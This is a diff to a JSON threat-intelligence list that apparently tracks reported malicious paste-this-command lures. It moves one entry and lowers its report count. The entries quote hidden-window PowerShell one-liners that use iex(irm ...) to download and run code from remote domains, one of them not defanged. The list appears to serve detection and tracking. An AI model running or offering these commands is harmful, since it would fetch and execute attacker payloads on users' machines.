@@ -726,23 +726,6 @@
     ]
   },
   {
-    "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 5,
-    "FirstSeen": "2026-11-26T14:59:30.123000+00:00",
-    "LastSeen": "2026-12-01T07:01:55.040000+00:00",
-    "ReportIds": [
-      "cmwxoht2w0fc80oml53cyksew",
-      "cmwxzxe6v0fw30omliqif8ni7",
-      "cmx23xm3o037u0oml286cojos",
-      "cmx3rzqcx07ye0omlhr73l324",
-      "cmx4cmw0z0g5h0oml1lsv1muw"
-    ],
-    "PayloadExamples": [
-      "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit"
-    ]
-  },
-  {
     "Pattern": "try{iwr <URL> >$null}catch{};iex(irm <URL>);exit",
     "DistinctPayloadCount": 1,
     "ReportCount": 5,
@@ -757,6 +740,22 @@
     ],
     "PayloadExamples": [
       "try{iwr https://hotelcapodistella-elba[.]com/KpV >$null}catch{};iex(irm ocaoaooaevcian[.]com/h);exit"
+    ]
+  },
+  {
+    "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 4,
+    "FirstSeen": "2026-11-26T20:19:33.103000+00:00",
+    "LastSeen": "2026-12-01T07:01:55.040000+00:00",
+    "ReportIds": [
+      "cmwxzxe6v0fw30omliqif8ni7",
+      "cmx23xm3o037u0oml286cojos",
+      "cmx3rzqcx07ye0omlhr73l324",
+      "cmx4cmw0z0g5h0oml1lsv1muw"
+    ],
+    "PayloadExamples": [
+      "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit"
     ]
   },
   {
